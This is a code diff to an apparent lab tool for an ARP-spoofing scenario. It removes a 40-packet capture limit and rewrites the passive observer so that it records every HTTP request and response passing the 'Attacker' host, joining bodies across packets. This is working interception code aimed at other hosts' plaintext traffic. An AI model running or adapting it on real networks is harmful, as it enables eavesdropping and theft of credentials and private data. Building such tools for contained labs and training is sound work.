@@ -17,15 +17,9 @@ from common import (main, event, result, check_stop, wait_stop, Cancelled,
 
 SYSCTL = Path('/proc/sys/net/ipv4')
 PRIVATE = tuple(map(ipaddress.IPv4Network, ('10.0.0.0/8', '172.16.0.0/12', '192.168.0.0/16')))
-MAX_CAPTURED_PACKETS = 40
-MAX_PAYLOAD_PREVIEW = 240
+MAX_PAYLOAD_PREVIEW = 400
+EVENT_PACKET_BATCH_SIZE = 50
 HTTP_PREFIXES = (b'GET ', b'POST ', b'PUT ', b'DELETE ', b'PATCH ', b'HEAD ', b'OPTIONS ', b'HTTP/')
-ICMP_TYPE_LABELS = {
-    0: 'echo-reply',
-    3: 'dest-unreach',
-    8: 'echo-request',
-    11: 'time-exceeded',
-}
 
 
 def command(*args):
@@ -185,81 +179,47 @@ def _sanitize_preview(raw_bytes):
     return cleaned
 
 
-def _summarize_packet(scapy, pkt, seq, target, peer, own_mac):
-    if not pkt.haslayer(scapy.IP):
-        return None
+def _summarize_http_packet(scapy, pkt, seq, target, peer, own_mac):
+    if not pkt.haslayer(scapy.IP) or not pkt.haslayer(scapy.TCP) or not pkt.haslayer(scapy.Raw):
+        return None, None
     ip = pkt[scapy.IP]
     src_ip = str(ip.src)
     dst_ip = str(ip.dst)
     if {src_ip, dst_ip} != {target, peer}:
-        return None
-    eth_src = ''
-    if pkt.haslayer(scapy.Ether):
-        eth_src = str(pkt[scapy.Ether].src).lower()
-        if eth_src == own_mac:
-            return None
+        return None, None
+    if pkt.haslayer(scapy.Ether) and str(pkt[scapy.Ether].src).lower() == own_mac:
+        return None, None
 
+    raw = bytes(pkt[scapy.Raw].load)
+    if not raw or not raw.startswith(HTTP_PREFIXES):
+        return None, None
+
+    tcp = pkt[scapy.TCP]
+    sport = int(tcp.sport)
+    dport = int(tcp.dport)
+    flags = str(tcp.flags)
     direction = 'target->client' if src_ip == target else 'client->target'
-    raw = bytes(pkt[scapy.Raw].load) if pkt.haslayer(scapy.Raw) else b''
-    sport = None
-    dport = None
-    flags = ''
+    first_line = raw.split(b'\r\n', 1)[0].split(b'\n', 1)[0].decode('utf-8', errors='replace').strip()
 
-    if pkt.haslayer(scapy.TCP):
-        tcp = pkt[scapy.TCP]
-        sport = int(tcp.sport)
-        dport = int(tcp.dport)
-        flags = str(tcp.flags)
-        if raw and raw.startswith(HTTP_PREFIXES):
-            proto = 'HTTP'
-            first_line = raw.split(b'\r\n', 1)[0].split(b'\n', 1)[0].decode('utf-8', errors='replace').strip()
-            info = first_line[:140]
-        elif (sport == 443 or dport == 443) or (
-            len(raw) >= 3 and raw[0] in (0x14, 0x15, 0x16, 0x17) and raw[1] == 0x03
-        ):
-            proto = 'TLS'
-            info = f'TLS {sport} -> {dport} [{flags}] {len(raw)}B'
-        else:
-            proto = 'TCP'
-            info = f'TCP {sport} -> {dport} [{flags}]' + (f' {len(raw)}B' if raw else '')
-    elif pkt.haslayer(scapy.UDP):
-        udp = pkt[scapy.UDP]
-        sport = int(udp.sport)
-        dport = int(udp.dport)
-        if pkt.haslayer(scapy.DNS) and pkt[scapy.DNS].qd:
-            proto = 'DNS'
-            qname_raw = getattr(pkt[scapy.DNS].qd, 'qname', b'')
-            qname = qname_raw.decode('utf-8', errors='replace').rstrip('.') if isinstance(qname_raw, bytes) else str(qname_raw)
-            kind = 'RESP' if pkt[scapy.DNS].qr else 'QUERY'
-            info = f'DNS {kind} {qname[:100]}'
-        else:
-            proto = 'UDP'
-            info = f'UDP {sport} -> {dport} ({len(raw)}B)'
-    elif pkt.haslayer(scapy.ICMP):
-        icmp = pkt[scapy.ICMP]
-        proto = 'ICMP'
-        label = ICMP_TYPE_LABELS.get(int(icmp.type), f'type={icmp.type}')
-        info = f'ICMP {label} id={getattr(icmp, "id", 0)} seq={getattr(icmp, "seq", 0)}'
-    else:
-        proto = f'IP({ip.proto})'
-        info = f'IP proto={ip.proto} {len(pkt)}B'
-
-    return {
+    entry = {
         'seq': seq,
         'ts': datetime.now(timezone.utc).isoformat(timespec='milliseconds').replace('+00:00', 'Z'),
-        'proto': proto,
+        'proto': 'HTTP',
         'direction': direction,
-        'src': f'{src_ip}:{sport}' if sport is not None else src_ip,
-        'dst': f'{dst_ip}:{dport}' if dport is not None else dst_ip,
+        'src': f'{src_ip}:{sport}',
+        'dst': f'{dst_ip}:{dport}',
         'length': len(pkt),
         'flags': flags,
-        'info': info,
-        'preview': _sanitize_preview(raw) if raw else '',
+        'info': first_line[:160],
+        'preview': _sanitize_preview(raw),
     }
+    needs_body = raw.endswith(b'\r\n\r\n')
+    flow_key = (src_ip, sport, dst_ip, dport) if needs_body else None
+    return entry, flow_key
 
 
 class PacketObserver:
-    """Bounded passive observer for lab traffic traversing the Attacker during S2."""
+    """Passive observer capturing all HTTP traffic traversing the Attacker during S2."""
     def __init__(self, scapy, iface, target, peer, target_mac, own_mac):
         self.scapy = scapy
         self.iface = iface
@@ -274,6 +234,8 @@ class PacketObserver:
         self.packets = []
         self.total = 0
         self.forwarded_from_target = 0
+        self._pending_body = {}
+        self._dirty_seqs = set()
         self._emitted = 0
         self.error = ''
 
@@ -281,7 +243,9 @@ class PacketObserver:
         if pkt is None or not pkt.haslayer(self.scapy.IP):
             return
         ip = pkt[self.scapy.IP]
-        if {str(ip.src), str(ip.dst)} != {self.target, self.peer}:
+        src_ip = str(ip.src)
+        dst_ip = str(ip.dst)
+        if {src_ip, dst_ip} != {self.target, self.peer}:
             return
         eth_src = ''
         if pkt.haslayer(self.scapy.Ether):
@@ -289,15 +253,37 @@ class PacketObserver:
             if eth_src == self.own_mac:
                 return
         with self._lock:
-            self.total += 1
-            if str(ip.src) == self.target and (not eth_src or eth_src == self.target_mac):
+            if src_ip == self.target and (not eth_src or eth_src == self.target_mac):
                 self.forwarded_from_target += 1
-            if len(self.packets) < MAX_CAPTURED_PACKETS:
-                entry = _summarize_packet(
-                    self.scapy, pkt, self.total, self.target, self.peer, self.own_mac
+            if not pkt.haslayer(self.scapy.TCP) or not pkt.haslayer(self.scapy.Raw):
+                return
+            tcp = pkt[self.scapy.TCP]
+            raw = bytes(pkt[self.scapy.Raw].load)
+            if not raw:
+                return
+            flow_key = (src_ip, int(tcp.sport), dst_ip, int(tcp.dport))
+            if raw.startswith(HTTP_PREFIXES):
+                next_seq = self.total + 1
+                entry, pending_flow = _summarize_http_packet(
+                    self.scapy, pkt, next_seq, self.target, self.peer, self.own_mac
                 )
                 if entry is not None:
+                    self.total = next_seq
                     self.packets.append(entry)
+                    if pending_flow is not None:
+                        self._pending_body[pending_flow] = entry
+                    else:
+                        self._pending_body.pop(flow_key, None)
+            elif flow_key in self._pending_body:
+                entry = self._pending_body.pop(flow_key)
+                body_preview = _sanitize_preview(raw)
+                if body_preview:
+                    combined = f"{entry['preview']}{body_preview}"
+                    if len(combined) > MAX_PAYLOAD_PREVIEW:
+                        combined = combined[:MAX_PAYLOAD_PREVIEW] + '…'
+                    entry['preview'] = combined
+                    entry['length'] += len(pkt)
+                    self._dirty_seqs.add(entry['seq'])
 
     def _loop(self):
         sock = self._sock
@@ -334,13 +320,19 @@ class PacketObserver:
 
     def drain_new(self):
         with self._lock:
-            batch = list(self.packets[self._emitted:])
+            updated = [
+                dict(self.packets[seq - 1])
+                for seq in sorted(self._dirty_seqs)
+                if 1 <= seq <= self._emitted
+            ]
+            self._dirty_seqs.clear()
+            fresh = [dict(p) for p in self.packets[self._emitted:]]
             self._emitted = len(self.packets)
-            return batch, self.total
+            return updated + fresh, self.total
 
     def snapshot(self):
         with self._lock:
-            return list(self.packets), self.total, self.forwarded_from_target > 0
+            return [dict(p) for p in self.packets], self.total, self.forwarded_from_target > 0
 
     def stop(self):
         self._stop.set()
@@ -353,6 +345,13 @@ class PacketObserver:
             except OSError:
                 pass
             self._sock = None
+
+
+def _emit_packet_batches(config, packets, total):
+    for start in range(0, len(packets), EVENT_PACKET_BATCH_SIZE):
+        event(config, 'progress', stage='ARP_PACKET_CAPTURED',
+              packets=packets[start:start + EVENT_PACKET_BATCH_SIZE],
+              total_captured=total)
 
 
 def run(config, scapy):
@@ -401,8 +400,7 @@ def run(config, scapy):
                     batch, total = observer.drain_new()
                     measurements['captured_packet_total'] = total
                     if batch:
-                        event(config, 'progress', stage='ARP_PACKET_CAPTURED',
-                              packets=batch, total_captured=total)
+                        _emit_packet_batches(config, batch, total)
                 event(config, 'progress', stage='ARP_REPLY_SENT',
                       measurements={k: v for k, v in measurements.items() if k != 'captured_packets'})
             wait_stop(min(interval, max(0, deadline - time.monotonic())))
@@ -426,12 +424,11 @@ def run(config, scapy):
             observer.stop()
             batch, total = observer.drain_new()
             if observe and batch:
-                event(config, 'progress', stage='ARP_PACKET_CAPTURED',
-                      packets=batch, total_captured=total)
+                _emit_packet_batches(config, batch, total)
             captured, total, forwarded_seen = observer.snapshot()
             measurements['captured_packets'] = captured
             measurements['captured_packet_total'] = total
-            measurements['captured_packets_truncated'] = total > MAX_CAPTURED_PACKETS
+            measurements['captured_packets_truncated'] = False
             measurements['forwarding_path_verified'] = forwarded_seen
         errors.extend(forwarding.restore())
         try:
@@ -443,7 +440,7 @@ def run(config, scapy):
     if failure:
         event(config, 'error', message=f'S2 {type(failure).__name__}; inspect local permissions and forwarding')
     summary = (
-        f"ARP send/restore operations finished · captured {measurements['captured_packet_total']} forwarded packet(s)."
+        f"ARP send/restore operations finished · captured {measurements['captured_packet_total']} HTTP packet(s)."
         if measurements['captured_packet_total'] > 0
         else 'ARP send/restore operations finished. Verify Target ARP cache and connectivity independently.'
     )
